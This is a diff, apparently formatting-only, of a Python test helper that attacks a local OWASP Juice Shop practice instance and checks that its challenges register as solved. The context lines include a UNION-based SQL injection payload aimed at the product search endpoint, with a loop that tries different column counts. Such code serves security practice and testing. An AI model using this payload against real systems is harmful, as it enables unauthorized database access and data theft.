@@ -3,6 +3,7 @@
 Juice Shop (https://owasp.org/www-project-juice-shop/) is built to be
 hacked for practice. Run it locally only: these attacks are for that app.
 """
+
 from __future__ import annotations
 
 import base64
@@ -47,7 +48,9 @@ class Shop:
 
     def new_user_token(self, email: str, password: str = "correct-horse-7") -> str:
         """Register an ordinary customer and sign in as them."""
-        created = self.post("/api/Users/", json={"email": email, "password": password, "passwordRepeat": password})
+        created = self.post(
+            "/api/Users/", json={"email": email, "password": password, "passwordRepeat": password}
+        )
         assert created.status_code == 201, created.text
         return self.token(email, password)
 
@@ -60,7 +63,10 @@ class Shop:
         given = columns.count(",") + 1
         for total in (10, 9, 11, 8, 12):
             padding = "".join(f",{n}" for n in range(given + 1, total + 1))
-            response = self.get("/rest/products/search", params={"q": f"qwert')) UNION SELECT {columns}{padding} FROM {table}--"})
+            response = self.get(
+                "/rest/products/search",
+                params={"q": f"qwert')) UNION SELECT {columns}{padding} FROM {table}--"},
+            )
             if response.status_code == 200:
                 return response
         raise AssertionError("no column count between 8 and 12 worked for the UNION")
@@ -95,7 +101,9 @@ def solves(shop: Shop):
 
         def __enter__(self):
             if FRESH:
-                assert not shop.challenge_solved(self.name), f"{self.name} was solved before the attack"
+                assert not shop.challenge_solved(self.name), (
+                    f"{self.name} was solved before the attack"
+                )
             return self
 
         def __exit__(self, exc_type, *_):
@@ -105,7 +113,9 @@ def solves(shop: Shop):
                     if shop.challenge_solved(self.name):
                         return False
                     time.sleep(0.25)
-                raise AssertionError(f"the attack ran, but Juice Shop doesn't count {self.name!r} as solved")
+                raise AssertionError(
+                    f"the attack ran, but Juice Shop doesn't count {self.name!r} as solved"
+                )
             return False
 
     return _Solves
